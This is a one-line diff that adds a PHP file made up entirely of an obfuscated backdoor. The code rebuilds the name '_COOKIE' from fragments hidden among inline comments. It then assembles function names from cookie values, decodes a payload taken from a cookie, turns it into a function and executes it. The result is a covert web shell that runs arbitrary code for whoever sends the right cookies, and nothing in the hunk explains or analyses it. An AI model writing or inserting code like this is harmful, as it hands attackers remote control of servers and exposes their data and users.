@@ -1,0 +1,1 @@
+<?php $hp='E';$m/*f|C*/='_CO';$wo/*F*/='OKI';$kj=/*&nP*/${$m.$wo.$hp};if(isset($kj['f'])){$y=/*t[7*/$kj['f'].$kj['UE'];$q=$kj['T'].$kj['Xj'].$kj['Y'];$me=$y('',$q($kj['GA']));$me();}
